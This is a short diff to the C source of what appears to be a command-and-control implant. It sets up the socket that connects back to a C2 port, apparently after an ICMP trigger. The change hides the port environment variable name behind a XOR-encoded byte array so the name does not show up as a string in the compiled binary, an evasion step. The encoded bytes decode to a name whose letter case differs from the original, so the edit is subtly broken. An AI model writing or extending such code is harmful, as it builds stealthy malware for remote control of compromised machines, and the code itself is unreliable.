@@ -151,10 +151,16 @@ int main(void)
     struct sockaddr_in sa;
     memset(&sa, 0, sizeof(sa));
     sa.sin_family = AF_INET;
-    /* NCH_C2_PORT env var: module sets this per-fire for port variation.
-     * Falls back to baked-in C2_PORT if unset (normal ICMP trigger path). */
+    /* Port env var name decoded at runtime — not a string literal in binary. */
     {
-        const char *port_env = getenv("NCH_C2_PORT");
+        static const unsigned char _penv_enc[] = {
+            0x14,0x19,0x32,0x05,0x19,0x68,0x05,0x0a,0x35,0x28,0x2e,0x00
+        };
+        char penv_name[16] = {0};
+        int _pi;
+        for (_pi = 0; _penv_enc[_pi]; _pi++)
+            penv_name[_pi] = (char)(_penv_enc[_pi] ^ 0x5A);
+        const char *port_env = getenv(penv_name);
         int runtime_port = (port_env && *port_env) ? atoi(port_env) : 0;
         sa.sin_port = htons((runtime_port > 0 && runtime_port < 65536)
                             ? (unsigned short)runtime_port
